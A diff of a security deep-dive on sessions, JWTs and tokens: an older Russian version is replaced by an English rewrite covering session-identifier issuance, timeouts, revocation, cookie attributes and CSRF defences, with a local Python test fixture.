@@ -1,800 +1,301 @@
 ---
-title: "Sessions, JWT и токены: механизмы аутентификации"
+title: "Sessions, JWTs, and Tokens: Continuity, Validation, and Revocation"
 created: 2026-02-11
-modified: 2026-02-11
+modified: 2026-10-28
 type: deep-dive
 status: published
 confidence: high
+lang: en
 tags:
   - topic/security
   - type/deep-dive
   - level/intermediate
 related:
-  - "[[authentication-authorization]]"
-  - "[[auth-oauth2-oidc]]"
-  - "[[auth-api-service-patterns]]"
-  - "[[security-cryptography-fundamentals]]"
-  - "[[security-https-tls]]"
+  - "authentication-authorization.md"
+  - "auth-oauth2-oidc.md"
+  - "auth-api-service-patterns.md"
+  - "security-cryptography-fundamentals.md"
+  - "security-https-tls.md"
+  - "auth-authorization-models.md"
 prerequisites:
-  - "[[authentication-authorization]]"
-  - "[[security-cryptography-fundamentals]]"
-reading_time: 31
+  - "authentication-authorization.md"
+  - "security-cryptography-fundamentals.md"
+reading_time: 40
 difficulty: 6
 ---
 
-# Sessions, JWT и токены: механизмы аутентификации
+# Sessions, JWTs, and Tokens: Continuity, Validation, and Revocation
 
-HTTP не помнит, кто ты. Каждый запрос -- чистый лист: сервер не знает, что предыдущий запрос пришёл от того же человека. Sessions, JWT и opaque-токены -- это три фундаментально разных ответа на один и тот же вопрос: как сохранить состояние аутентификации поверх протокола без состояния. Ключевой инсайт: ни один из этих подходов не является "лучшим" -- каждый решает проблему идентификации ценой конкретных компромиссов в безопасности, масштабируемости и сложности.
+A user signs in once and then makes hundreds of requests. Each protected operation still needs evidence that the request belongs to an acceptable session or delegated grant. HTTP's stateless semantics do not prevent the application from maintaining state; the application chooses how later requests carry a reference or an assertion that it can validate.
 
----
+A session, an opaque token, and a JWT are not three mutually exclusive architectures. A session identifier is often an opaque bearer token. A JWT is a representation of claims that can participate in a session or OAuth protocol. Either representation can travel in a cookie or an Authorization header. Keeping those axes separate prevents misleading claims such as “JWTs prevent CSRF” or “cookies make XSS harmless.”
 
-## Теоретические основы
+Read [Authentication Authorization](authentication-authorization.md) for the larger identity/access distinction and [Security Cryptography Fundamentals](security-cryptography-fundamentals.md) for MACs, signatures, and encryption. This chapter follows one credential through issuance, presentation, verification, renewal, and revocation. The examples exercise those contracts locally; they do not implement an identity provider or prove a real user's password or passkey.
 
-> **Определение.** Аутентификация на основе токенов — это механизм сохранения состояния идентификации поверх протокола без состояния (HTTP), при котором клиент предъявляет серверу криптографически верифицируемый артефакт вместо повторной передачи учётных данных при каждом запросе.
+## A reference token points to authority held elsewhere
 
-### Историческая хронология
+After an authenticated login, a server can generate an unpredictable session identifier, store the corresponding principal and lifecycle state, and return the identifier to the client. On a later request, the server resolves the reference and checks the session and current account conditions. The browser need not contain the account's roles or private profile fields.
 
-| Год | Событие | Значение |
-|-----|---------|----------|
-| 1994 | Lou Montulli (Netscape) изобретает cookies | Первый механизм сохранения состояния в HTTP |
-| 1997 | RFC 2109 — первая спецификация cookies | Формализация «HTTP State Management Mechanism» |
-| 2000 | Появление sticky sessions в load balancers | Попытка масштабирования stateful-подхода |
-| 2011 | RFC 6265 (Barth A.) — современная спецификация cookies | Определение атрибутов Secure, HttpOnly, Domain, Path |
-| 2012 | RFC 6749 — OAuth 2.0 Authorization Framework | Token-based авторизация для API |
-| 2015 | RFC 7519 (Jones M., Bradley J., Sakimura N.) — JSON Web Token | Стандартизация self-contained токенов |
-| 2020 | RFC 6265bis — атрибут SameSite по умолчанию | Защита от CSRF на уровне протокола |
-| 2023 | RFC 9449 — DPoP (Demonstration of Proof-of-Possession) | Привязка bearer-токенов к криптографическому ключу клиента |
-
-### Структура JWT (RFC 7519)
-
-JWT состоит из трёх частей, разделённых точками, каждая — Base64URL-кодированная строка:
-- **Header** — метаданные: алгоритм подписи (`alg`) и тип токена (`typ`)
-- **Payload** — claims (утверждения): registered (`iss`, `sub`, `aud`, `exp`, `iat`), public и private
-- **Signature** — `HMAC-SHA256(base64url(header) + "." + base64url(payload), secret)` для HS256, или RSA/ECDSA-подпись для асимметричных алгоритмов
-
-> **Ключевой принцип.** Stateful (sessions) vs stateless (JWT) — это не выбор «лучше/хуже», а фундаментальный архитектурный trade-off: sessions перекладывают хранение состояния на сервер (централизация, мгновенный отзыв), JWT — на клиента (децентрализация, масштабируемость, но невозможность мгновенного отзыва без дополнительной инфраструктуры).
-
-### Атрибуты безопасности cookies
-
-| Атрибут | Назначение | Защита от |
-|---------|-----------|-----------|
-| `Secure` | Передача только по HTTPS | Перехват по сети |
-| `HttpOnly` | Недоступность из JavaScript | XSS-кража |
-| `SameSite=Strict` | Отправка только с того же сайта | CSRF-атаки |
-| `SameSite=Lax` | Отправка при top-level навигации | CSRF с POST |
-| `Domain` / `Path` | Ограничение области видимости | Утечка на поддомены |
-
-**См. также:** [[security-cryptography-fundamentals]] — криптографические примитивы (HMAC, RSA, ECDSA), лежащие в основе подписей JWT; [[auth-oauth2-oidc]] — использование JWT в OAuth 2.0 потоках.
-
----
-
-## Зачем это знать
-
-HTTP (HyperText Transfer Protocol) -- stateless-протокол. Это означает, что сервер не сохраняет никакой информации между запросами. Когда вы отправляете GET-запрос на `/profile`, сервер не знает, что пять секунд назад вы отправили POST на `/login` с правильным паролем. Для сервера каждый запрос -- незнакомец.
-
-Это архитектурное решение было принято сознательно. Тим Бернерс-Ли и его команда в CERN в 1991 году проектировали HTTP для обмена научными документами, где состояние не нужно: запросил страницу -- получил страницу. Statelessness упрощает сервер: не нужно хранить контекст тысяч одновременных клиентов, не нужно синхронизировать состояние между серверами, не нужно решать, когда "забыть" клиента.
-
-Но когда веб перестал быть коллекцией статических страниц и стал платформой для приложений -- почтовых клиентов, интернет-банков, социальных сетей -- отсутствие состояния превратилось из преимущества в проблему. Невозможно показать "Ваши письма", если сервер не знает, кто "вы". Невозможно обработать перевод денег, если сервер не уверен, что запрос пришёл от владельца счёта.
-
-Механизмы аутентификации -- sessions, JWT, opaque tokens -- это мост между stateless HTTP и stateful приложениями. Понимание их устройства, trade-offs и уязвимостей критично для любого разработчика, работающего с веб-приложениями, API или мобильными клиентами.
-
-> **Ключевая идея:** Различие между sessions и JWT -- это не различие между "старым" и "новым", а различие между двумя фундаментальными подходами к распределению ответственности: сервер хранит состояние (sessions) или клиент носит его с собой (JWT).
-
----
-
-## Терминология
-
-| Термин | Что это | Аналогия из реальной жизни |
-|--------|---------|---------------------------|
-| **Session** | Запись на сервере о текущем пользователе, связанная с cookie в браузере | Номерок в гардеробе: отдал пальто, получил номерок, показываешь номерок -- получаешь пальто |
-| **JWT** | JSON Web Token -- самодостаточный подписанный токен с данными внутри | Паспорт с голограммой: данные внутри документа, подпись подтверждает подлинность, не нужно звонить в МИД |
-| **Opaque token** | Случайная строка без встроенных данных, требующая серверной валидации | Банковская карта: номер на карте ничего не значит без обращения к банку |
-| **Access token** | Короткоживущий токен для доступа к защищённым ресурсам | Дневной пропуск: действует 8 часов, потом нужен новый |
-| **Refresh token** | Долгоживущий токен для получения нового access token | Трудовой договор: пока он действует, вам каждый день выдают новый пропуск |
-| **CSRF** | Cross-Site Request Forgery -- атака, использующая автоматическую отправку cookies | Поддельное письмо от вашего имени: банк видит ваши cookies и выполняет запрос |
-| **XSS** | Cross-Site Scripting -- внедрение вредоносного JavaScript-кода | Подброшенный диктофон: записывает всё, что происходит в вашем браузере |
-| **Claim** | Утверждение о пользователе внутри JWT (имя, роль, время истечения) | Графа в паспорте: "Фамилия", "Дата рождения", "Срок действия" |
-| **Bearer token** | Токен, который даёт доступ любому его предъявителю | Ключ от квартиры: кто нашёл -- тот и откроет, без вопросов "а вы кто?" |
-
----
-
-## Prerequisites
-
-| Prerequisite | Что нужно знать | Почему |
-|-------------|----------------|--------|
-| [[authentication-authorization]] | Разница AuthN vs AuthZ, обзор способов аутентификации, OAuth 2.0 flows | Текущий файл углубляет механизмы AuthN, не повторяя основы |
-| [[security-cryptography-fundamentals]] | Симметричное и асимметричное шифрование, хеширование, HMAC, цифровые подписи | JWT использует HMAC и RSA для подписи, без понимания криптографии подпись -- "магия" |
-
----
-
-## Историческая справка
-
-### Проблема stateless HTTP: хронология решений
-
-История механизмов аутентификации в вебе -- это история постепенного усложнения, где каждое новое решение появлялось как ответ на ограничения предыдущего.
-
-**1991 -- HTTP без аутентификации.** Первая версия HTTP (HTTP/0.9) не предусматривала никакого механизма идентификации. Веб был коллекцией публичных документов. Каждый запрос -- анонимный.
-
-**1996 -- HTTP Basic Auth (RFC 2617).** Первая попытка добавить аутентификацию. Браузер отправляет логин и пароль в заголовке `Authorization: Basic base64(user:pass)` с каждым запросом. Проблема очевидна: пароль передаётся в открытом виде (Base64 -- это кодировка, не шифрование). Без HTTPS любой, перехватывающий трафик, получает пароль. Кроме того, нет механизма "выйти" -- браузер продолжает отправлять заголовок до закрытия.
-
-**1997 -- HTTP Digest Auth (RFC 2069).** Попытка решить проблему передачи пароля. Вместо пароля отправляется его хеш с одноразовым nonce. Звучит лучше, но на практике оказалось сложным в реализации и ненадёжным -- уязвимо для man-in-the-middle без HTTPS. Digest Auth так и не получил широкого распространения.
-
-**1994 -- Cookies (Netscape, Lou Montulli).** Параллельно с развитием HTTP аутентификации, инженер Netscape Лу Монтулли решил другую проблему: как реализовать корзину в интернет-магазине. Его решение -- cookies: небольшие фрагменты данных, которые сервер просит браузер сохранить и отправлять с каждым последующим запросом. Cookies сами по себе не являются механизмом аутентификации, но стали фундаментом для session-based authentication.
-
-> **Ключевая идея:** Cookies были изобретены для корзины покупок, не для аутентификации. Их адаптация под sessions -- побочный эффект, который определил архитектуру веб-безопасности на следующие 30 лет.
-
-**1997-2000 -- Session-based authentication.** Комбинация cookies и серверного хранилища стала стандартным подходом. PHP, Java Servlets, ASP -- все серверные платформы реализовали sessions. Механизм прост: при логине сервер создаёт запись (session), генерирует уникальный ID и отправляет его в cookie. При каждом запросе браузер автоматически отправляет cookie, сервер находит session по ID.
-
-**2010-2015 -- Кризис масштабирования.** С ростом мобильных приложений и микросервисов session-based authentication столкнулся с проблемами. Мобильные приложения не имеют cookie jar, как браузеры. Микросервисы требуют аутентификации между сервисами, а не между браузером и сервером. Sticky sessions (привязка клиента к конкретному серверу) противоречат принципу горизонтального масштабирования.
-
-**2015 -- JWT (RFC 7519, IETF JOSE Working Group).** JSON Web Token стал ответом на проблему масштабирования. Токен содержит всю необходимую информацию (claims) и подписан криптографически. Сервер не хранит состояние -- он проверяет подпись и доверяет данным внутри токена. Спецификацию разработала рабочая группа JOSE (JSON Object Signing and Encryption) в IETF, основные авторы -- Michael Jones (Microsoft), John Bradley и Nat Sakimura.
-
-**2020+ -- Гибридные подходы.** Практика показала, что чистый JWT создаёт проблему отзыва, а чистые sessions -- проблему масштабирования. Индустрия пришла к гибридным схемам: JWT как access token + opaque refresh token в httpOnly cookie + Redis для blacklist.
-
-```
-Timeline аутентификации в вебе:
-
-1991  1994    1996    1997         2015    2020+
- │     │       │       │            │       │
- ▼     ▼       ▼       ▼            ▼       ▼
-HTTP   Cookies Basic   Sessions    JWT     Hybrid
-       (Lou    Auth    (server-    (IETF   (JWT +
-       Montulli)(RFC   side +      JOSE    sessions
-       Netscape 2617)  cookies)    WG)     + Redis)
- │              │                   │
- │   Проблема:  │    Проблема:      │    Проблема:
- │   пароль в   │    масштабиро-    │    нет отзыва
- │   каждом     │    вание,         │    до expiration
- │   запросе    │    мобильные      │
- │              │    клиенты        │
- ▼              ▼                   ▼
- Каждое решение порождало новую проблему
+```mermaid
+sequenceDiagram
+    participant B as Browser
+    participant A as Application
+    participant S as Session authority
+    B->>A: Complete authenticated login
+    A->>S: Create fresh session and lifecycle state
+    A-->>B: Set protected session cookie
+    B->>A: Request with attached cookie
+    A->>S: Resolve and check current session
+    S-->>A: Principal or refusal
+    A->>A: Authorize this resource operation
+    A-->>B: Permitted result or explicit denial
 ```
 
-Мы разобрали, ПОЧЕМУ появились эти механизмы. Теперь разберём, КАК каждый из них работает изнутри.
+A bearer credential grants its holder the ability to present that credential; unpredictability and protected transport are essential. Use a cryptographically secure generator with sufficient entropy, not a sequential account number or a timestamp. Keep raw credentials out of URLs, logs, analytics, and error messages. A high-entropy reference can be stored as a cryptographic digest in the server database so an ordinary read of that table does not directly reveal usable bearer strings. That is different from password hashing: human-chosen passwords need defenses against low-entropy guessing.
 
----
+The [SQLite state exercise](examples/auth_state_lab.py) creates identifiers from thirty-two random bytes and stores their SHA-256 digests. Its `login` method receives an already authenticated fixture principal; it does not check a password. Session records include the issuer/subject/tenant identity, account epoch, creation and last-seen times, absolute expiration, idle interval, and a separate CSRF-token digest. The tests verify that stored hashes are not the issued bearer values.
 
-## Sessions: stateful-аутентификация
+The following fixture runs with `300-systems/security/examples` on `PYTHONPATH`. Notice that possession of the session identifier does not supply the separate CSRF value for an unsafe operation:
 
-### Механизм работы
+```python
+from pathlib import Path
+from tempfile import TemporaryDirectory
+from auth_state_lab import Principal, Store
 
-Session-based authentication -- это подход, при котором сервер берёт на себя ответственность за хранение состояния аутентификации. Клиент (браузер) хранит только идентификатор сессии -- случайную строку, которая сама по себе не несёт никакой информации.
-
-Процесс работает в четыре шага. Первый: пользователь отправляет логин и пароль. Второй: сервер проверяет учётные данные, создаёт запись о сессии в хранилище (память, база данных, Redis) и генерирует уникальный session ID -- криптографически случайную строку длиной 128+ бит. Третий: сервер отправляет session ID клиенту в заголовке `Set-Cookie`. Четвёртый: при каждом последующем запросе браузер автоматически включает cookie с session ID, сервер находит соответствующую запись в хранилище и знает, кто перед ним.
-
-```
-Поток session-based аутентификации:
-
-  Браузер                              Сервер          Session Store
-    │                                    │                  │
-    │  1. POST /login                    │                  │
-    │     {email, password}              │                  │
-    │──────────────────────────────────▶│                  │
-    │                                    │                  │
-    │                    2. Проверить     │  3. Создать     │
-    │                       пароль       │     session     │
-    │                                    │────────────────▶│
-    │                                    │   {id: "x7k2",  │
-    │                                    │    userId: 42,   │
-    │                                    │    role: "user"} │
-    │                                    │                  │
-    │  4. Set-Cookie: sid=x7k2;          │                  │
-    │     HttpOnly; Secure; SameSite     │                  │
-    │◀──────────────────────────────────│                  │
-    │                                    │                  │
-    │  5. GET /profile                   │                  │
-    │     Cookie: sid=x7k2               │                  │
-    │──────────────────────────────────▶│                  │
-    │                                    │  6. Найти x7k2  │
-    │                                    │────────────────▶│
-    │                                    │  {userId: 42}   │
-    │                                    │◀────────────────│
-    │  7. 200 OK                         │                  │
-    │     {name: "Алексей", ...}         │                  │
-    │◀──────────────────────────────────│                  │
+with TemporaryDirectory() as directory:
+    store = Store(Path(directory) / "sessions.sqlite")
+    store.init()
+    alice = Principal("issuer-A", "alice", "acme")
+    store.add_user(alice)  # trusted fixture provisioning, not identity proof
+    session, csrf = store.login(alice, now=0)
+    assert store.authenticate(session, now=1) == alice
+    assert store.authenticate(session, now=2, unsafe=True) is None
+    assert store.authenticate(session, now=2, unsafe=True, csrf=csrf) == alice
+    store.logout(session)
+    assert store.authenticate(session, now=3) is None
 ```
 
-### Аналогия: гардероб в театре
+### Fresh identifiers, idle time, and absolute time
 
-Представьте гардероб в театре. Вы приходите, сдаёте пальто (логин + пароль), получаете номерок (session ID). Номерок -- это маленький пластиковый кружок с числом "47". Число "47" само по себе ничего не значит. Ваше пальто не хранится внутри номерка -- оно висит в гардеробе (серверное хранилище). Когда вы показываете номерок, гардеробщик (сервер) ищет вешалку 47 и отдаёт ваше пальто.
+Regenerate the session credential after authentication or an important privilege transition so a pre-login identifier does not become the authenticated credential. An attacker who arranged for the victim to use a known identifier should not inherit the victim's later login. Define what happens to concurrent tabs and in-flight requests during regeneration; do not accept any caller-provided “new session ID” as proof of continuity.
 
-Эта аналогия точна в нескольких важных деталях. Во-первых, потеря номерка -- серьёзная проблема: нашедший его может забрать ваше пальто (session hijacking). Во-вторых, гардероб имеет ограниченную ёмкость (серверная память). В-третьих, если вы придёте в другой театр с тем же номерком -- ничего не получите (session привязана к конкретному серверу, если нет shared store).
+An idle timeout expires a session after inactivity. An absolute timeout bounds its lifetime even when activity continues. They serve different purposes: continually updating last-seen time must not renew the absolute lifetime forever. Reauthentication after a risk event is another policy, not merely a cookie expiration setting. [OWASP's session guide](https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html) discusses renewal, idle and absolute timeout, and manual expiration.
 
-### Эволюция серверного хранилища
+The exercise checks expiration at the boundary, touches idle state only after a successful check, and refuses a backwards time input. It uses explicit fixture times to make behavior deterministic. A deployed durable store needs a consistent clock policy across hosts and restarts; a process-local monotonic timestamp cannot simply be compared with a persisted timestamp from another machine. Browser cookie expiration also cannot substitute for server-side expiration.
 
-Первые реализации sessions хранили данные прямо в оперативной памяти процесса сервера. Для одного сервера это работает отлично: поиск по ключу в хеш-таблице -- O(1), никаких сетевых вызовов. Но у in-memory storage есть два фатальных недостатка. Первый: при перезагрузке сервера все сессии пропадают -- каждый пользователь "разлогинивается". Второй: если серверов несколько (за load balancer), запрос может попасть на сервер, который не знает эту сессию.
+### Shared state has a failure and freshness contract
 
-Файловая система решила проблему перезагрузки: сессия записывается в файл, при старте сервер читает файлы. PHP до сих пор по умолчанию хранит сессии в файлах (`/tmp/sess_*`). Но файловая система не решает проблему нескольких серверов и работает медленнее, чем память.
+A process-local session table is simple but disappears on restart and is not visible to another worker. A shared database or key-value authority can let multiple application replicas resolve the same credential. Connection pools, cache layers, replication, persistence, partitioning, and failover then determine the availability and freshness of that check. There is no storage technology that makes scaling or revocation unlimited.
 
-База данных (MySQL, PostgreSQL) решила обе проблемы: данные персистентны и доступны всем серверам. Но за это пришлось заплатить латентностью: каждый запрос добавляет SQL-запрос к базе данных. При тысячах запросов в секунду база данных становится узким местом.
+Session affinity can be useful for locality, but it does not replace an explicit recovery plan for node loss or session migration. A shared store also does not eliminate every single point of failure merely by being network-accessible. Compare the operational contract with [Databases Replication Sharding](../databases/databases-replication-sharding.md) and [Databases Backup Recovery](../databases/databases-backup-recovery.md) before making an availability claim.
 
-Redis и Memcached стали золотым стандартом для session storage к 2015 году. Redis -- это in-memory key-value store с опциональной персистентностью. Он сочетает скорость оперативной памяти (субмиллисекундные запросы) с доступностью по сети (все серверы могут обращаться к одному Redis). Встроенный механизм TTL (Time To Live) автоматически удаляет истёкшие сессии. Redis Cluster обеспечивает горизонтальное масштабирование и отказоустойчивость.
+For logout, revoke the server-side session and remove the corresponding browser cookie. Deleting only the local cookie leaves any copied credential usable while the server still accepts it. A user-wide session epoch can invalidate sessions under an account, but recipients must check the authoritative epoch with an appropriate freshness policy. Cached epochs, asynchronous replicas, and already admitted operations make “instant logout everywhere” a statement that requires a defined boundary.
 
-> **Ключевая идея:** Эволюция session storage (память → файлы → БД → Redis) -- это микрокосм общей эволюции в распределённых системах: от простого и локального к сложному и распределённому, где каждый шаг решает проблемы предыдущего.
+## Cookies carry state under browser rules
 
-### Проблема масштабирования
+A cookie is a browser-managed storage and attachment mechanism. It is not intrinsically a session and can contain an opaque reference, a signed artifact, or another application value. The server chooses a narrow scope and security attributes; the browser applies its attachment rules on later requests.
 
-Когда за load balancer стоят несколько серверов, возникает вопрос: на какой сервер отправить запрос пользователя, если его сессия создана на сервере A?
-
-**Sticky sessions** (session affinity) -- первое решение. Load balancer запоминает, что пользователь X привязан к серверу A, и всегда отправляет его запросы туда. Проблемы: если сервер A упадёт -- все его сессии потеряны. Нагрузка распределяется неравномерно -- один сервер может быть перегружен, пока другие простаивают. Невозможен auto-scaling: новые серверы не получают трафик от существующих пользователей.
-
-**Shared session store** (Redis/Memcached) -- правильное решение. Все серверы обращаются к одному хранилищу. Любой сервер может обслужить любой запрос. Сервер может упасть без потери сессий. Auto-scaling работает без ограничений. Цена -- дополнительная зависимость (Redis) и сетевой вызов на каждый запрос.
-
-### Атаки на sessions
-
-Sessions уязвимы для нескольких категорий атак, и понимание каждой из них критично для безопасной реализации.
-
-**CSRF (Cross-Site Request Forgery)** -- самая известная уязвимость session-based authentication. Механизм атаки основан на том, что браузер автоматически включает cookies в каждый запрос к домену, независимо от того, откуда этот запрос инициирован. Если пользователь залогинен в банк (есть session cookie) и заходит на вредоносный сайт, этот сайт может отправить запрос к банку от имени пользователя. Браузер автоматически приложит cookie -- банк увидит валидную сессию и выполнит запрос.
-
-Защита от CSRF эволюционировала: от CSRF-токенов (сервер генерирует одноразовый токен, вставляет в форму, проверяет при получении) к атрибуту `SameSite` в cookies (2016, Chrome 51). SameSite cookie со значением `Strict` или `Lax` не отправляется при cross-origin запросах, что нейтрализует CSRF без дополнительных токенов.
-
-**Session fixation** -- атака, при которой злоумышленник "навязывает" жертве известный ему session ID до аутентификации. Если сервер не генерирует новый session ID при логине, злоумышленник может использовать навязанный ID после того, как жертва аутентифицируется. Защита: всегда создавать новый session ID при смене уровня привилегий (логин, повышение роли).
-
-**Session hijacking** -- перехват session ID. Векторы: незашифрованный трафик (HTTP без TLS), XSS (вредоносный JavaScript читает cookie, если не установлен httpOnly), предсказуемые session ID (если генератор не криптографически стойкий). Защита: HTTPS, httpOnly cookies, криптографически случайные ID.
-
-Мы разобрали, как работает stateful-подход с серверным хранилищем. Но что если убрать хранилище совсем? Что если клиент будет носить всю информацию о себе в каждом запросе -- и серверу останется лишь проверить подлинность этой информации?
-
----
-
-## JWT: stateless-аутентификация
-
-### Принцип работы
-
-JWT (JSON Web Token, произносится "джот") -- это подход, при котором сервер не хранит состояние аутентификации. Вместо этого он создаёт самодостаточный токен, который содержит всю необходимую информацию (кто пользователь, какие у него права, когда токен истекает) и подписывает его криптографической подписью.
-
-Процесс: пользователь отправляет логин и пароль. Сервер проверяет учётные данные и формирует JWT -- строку, содержащую данные (claims) и подпись. Сервер возвращает JWT клиенту. Клиент сохраняет JWT и при каждом запросе отправляет его в заголовке `Authorization: Bearer <token>`. Сервер получает токен, проверяет подпись (не обращаясь ни к какому хранилищу) и, если подпись верна, доверяет данным внутри токена.
-
-### Аналогия: паспорт с голограммой
-
-Представьте международный паспорт. Внутри -- ваши данные: имя, дата рождения, гражданство, фотография, срок действия. На каждой странице -- голограмма и водяные знаки, которые невозможно подделать без доступа к государственному печатному оборудованию.
-
-Когда вы показываете паспорт на границе, пограничник не звонит в МИД вашей страны для проверки. Он смотрит на голограмму (подпись), проверяет, что она не нарушена, и доверяет данным внутри. Если срок действия истёк -- паспорт недействителен (claim `exp`). Если фотография не совпадает -- отказ.
-
-JWT работает аналогично. "Данные" -- это payload (claims). "Голограмма" -- это криптографическая подпись. "Пограничник" -- это сервер, проверяющий подпись. "МИД" -- это session store, к которому обращаться не нужно. И так же, как паспорт, JWT можно прочитать -- данные не зашифрованы. Любой может открыть паспорт и прочитать имя. Но подделать подпись -- невозможно.
-
-### Структура JWT
-
-JWT состоит из трёх частей, разделённых точками: `Header.Payload.Signature`. Каждая часть закодирована в Base64URL -- варианте Base64, безопасном для URL (символы `+` и `/` заменены на `-` и `_`, убраны паддинговые `=`).
-
-```
-Структура JWT:
-
-eyJhbGciOi...  .  eyJzdWIiOi...  .  SflKxwRJSM...
-─────┬──────     ─────┬──────     ─────┬──────
-     │                │                │
-  Header           Payload         Signature
-  (алгоритм)      (данные)        (подпись)
-
-┌──────────────────────────────────────────────────┐
-│ HEADER (декодированный)                           │
-│ {                                                │
-│   "alg": "RS256",    // Алгоритм подписи          │
-│   "typ": "JWT"       // Тип токена                │
-│ }                                                │
-├──────────────────────────────────────────────────┤
-│ PAYLOAD (декодированный) -- НЕ ЗАШИФРОВАН!        │
-│ {                                                │
-│   "iss": "auth.example.com",  // Кто выдал        │
-│   "sub": "user_42",           // О ком токен       │
-│   "aud": "api.example.com",   // Для кого          │
-│   "exp": 1739400000,          // Когда истекает     │
-│   "iat": 1739313600,          // Когда выдан        │
-│   "nbf": 1739313600,          // Не раньше чем      │
-│   "jti": "unique-id-123",     // Уникальный ID      │
-│   "role": "admin",            // Приватный claim    │
-│   "email": "user@example.com" // Приватный claim    │
-│ }                                                │
-├──────────────────────────────────────────────────┤
-│ SIGNATURE                                         │
-│ RS256(                                            │
-│   base64url(header) + "." + base64url(payload),  │
-│   privateKey                                      │
-│ )                                                │
-└──────────────────────────────────────────────────┘
-
-⚠️  Base64URL -- это КОДИРОВКА, не шифрование!
-    Любой может декодировать payload:
-    atob("eyJzdWIiOiJ1c2VyXzQyIn0") → {"sub":"user_42"}
+```http
+Set-Cookie: __Host-session=<unpredictable-value>; Path=/; Secure; HttpOnly; SameSite=Lax
 ```
 
-**Header** указывает алгоритм подписи (`alg`) и тип токена (`typ`). Это метаданные, необходимые для верификации. Сервер, получив токен, читает header, чтобы понять, каким алгоритмом проверять подпись.
+This is an illustrative session-cookie configuration. The `__Host-` prefix requires the supported browser's host-cookie conditions, including `Secure`, `Path=/`, and no `Domain`. `Secure` limits attachment to secure transport under the browser's rules. `HttpOnly` withholds the value from ordinary page JavaScript. Omitting `Domain` makes the cookie host-only. `Path` controls attachment scope, but is not a reliable isolation boundary between mutually hostile applications on the same origin.
 
-**Payload** содержит claims -- утверждения о пользователе. RFC 7519 определяет семь registered claims (зарезервированных):
+Cookie rules have evolved since [RFC 6265](https://www.rfc-editor.org/rfc/rfc6265.html), which did not define today's SameSite attribute. Consult the [current cookie specification work](https://datatracker.ietf.org/doc/draft-ietf-httpbis-rfc6265bis/) and actual target-browser behavior for newer attributes and defaults. Do not describe a draft as a published RFC or assume all clients enforce an attribute identically.
 
-- **iss** (issuer) -- кто выдал токен. В микросервисной архитектуре это адрес auth-сервиса. Получатель проверяет, что доверяет этому issuer.
-- **sub** (subject) -- о ком токен. Обычно user ID. Уникально идентифицирует пользователя.
-- **aud** (audience) -- для кого предназначен токен. API-сервер отклонит токен, если его aud не совпадает с ожидаемым. Это предотвращает использование токена, выданного для одного сервиса, в другом.
-- **exp** (expiration time) -- Unix timestamp, после которого токен недействителен. Сервер ОБЯЗАН отклонить токен с истёкшим exp.
-- **nbf** (not before) -- Unix timestamp, до которого токен не принимается. Позволяет создать токен "на будущее".
-- **iat** (issued at) -- Unix timestamp создания токена. Информационный claim, полезный для аудита.
-- **jti** (JWT ID) -- уникальный идентификатор токена. Используется для предотвращения повторного использования (replay protection): сервер запоминает jti использованных токенов.
+### Same-site and same-origin answer different questions
 
-Public claims -- стандартизированные расширения (зарегистрированные в IANA). Private claims -- произвольные данные, определённые соглашением между сторонами (`role`, `email`, `tenant_id`). Важно: payload не зашифрован, поэтому private claims не должны содержать чувствительных данных (пароли, номера кредитных карт, персональные данные, подпадающие под GDPR).
+An origin includes scheme, host, and port. A site is a different browser concept based on the scheme and registrable-domain context. A request between two different origins can still be same-site. SameSite cookies therefore cannot be explained as “sent only to the same origin.”
 
-**Signature** -- криптографическая подпись header и payload. Подпись гарантирует две вещи: целостность (данные не были изменены после подписания) и подлинность (токен создан обладателем секретного ключа). Изменение хотя бы одного символа в header или payload делает подпись недействительной.
+`SameSite=Lax` permits some navigation contexts while restricting others; `Strict` is more restrictive and can affect legitimate entry flows. `SameSite=None` allows cross-site attachment when its required security conditions hold, subject to other browser privacy policies. Choose the value alongside the actual sign-in and embedding flows, not as a universal default detached from the product.
 
-### Алгоритмы подписи
+In the [owned browser exercise](examples/browser_session_check.js), a Lax host cookie is attached to a POST from another HTTPS origin on the same host but a different port. A cross-site POST from `127.0.0.1` to `localhost` does not carry that cookie in the tested browser. The same-site foreign-origin action is still rejected by the application's exact Origin check. This makes the difference observable rather than relying on a slogan about SameSite.
 
-Выбор алгоритма подписи -- одно из ключевых архитектурных решений при работе с JWT. Существуют три основных семейства алгоритмов.
+### CSRF concerns ambient authority
 
-**HS256 (HMAC-SHA256)** -- симметричный алгоритм. Один и тот же секретный ключ используется и для создания подписи, и для её проверки. Это быстро и просто, но создаёт проблему: каждый сервис, который должен проверять JWT, должен знать секретный ключ. А тот, кто знает ключ, может создавать новые токены. В монолитном приложении это не проблема -- ключ один, сервер один. В микросервисной архитектуре это означает, что компрометация любого сервиса позволяет создавать произвольные токены.
+When a browser automatically attaches a credential, a hostile site may be able to initiate a request using that ambient authority. That is the core CSRF problem. The token's internal representation does not change the attachment behavior: putting a JWT in an automatically attached cookie still requires a CSRF design.
 
-**RS256 (RSA-SHA256)** -- асимметричный алгоритм. Auth-сервис подписывает токены приватным ключом (который знает только он). Все остальные сервисы проверяют подпись публичным ключом. Публичный ключ можно раздавать свободно -- он позволяет проверить подпись, но не создать новую. Это идеальная схема для микросервисов: auth-сервис хранит приватный ключ, остальные сервисы получают публичный через JWKS (JSON Web Key Set) endpoint.
+Use appropriate request-method rules, origin validation, and a session-bound CSRF mechanism for state-changing operations, with SameSite as another layer. A synchronizer token can be stored server-side and presented by the page in a request field or header. It need not be single-use for every request; any replay/lifecycle rule is a separate design choice. The server checks that it belongs to the current session rather than accepting any well-formed token.
 
-**ES256 (ECDSA-P256)** -- асимметричный алгоритм на эллиптических кривых. По безопасности сопоставим с RS256, но использует ключи в 10 раз короче (256 бит вместо 2048) и генерирует подписи меньшего размера. Это важно для мобильных клиентов и IoT, где размер токена влияет на трафик. ES256 -- рекомендованный выбор для новых проектов с 2020-х годов.
+[OWASP's CSRF guide](https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html) explains these patterns and why XSS can defeat CSRF protections by acting within the trusted origin. CORS controls which cross-origin responses script may read and which non-simple requests may proceed; it is not a general proof that a state-changing request could not be sent. The fixture uses simple cross-origin requests to observe actual cookie attachment at the server.
 
-| Критерий | HS256 | RS256 | ES256 |
-|----------|-------|-------|-------|
-| Тип | Симметричный | Асимметричный | Асимметричный |
-| Ключ для подписи | Shared secret | Private key | Private key |
-| Ключ для проверки | Тот же shared secret | Public key | Public key |
-| Скорость подписи | Быстро | Медленно | Среднее |
-| Скорость проверки | Быстро | Среднее | Среднее |
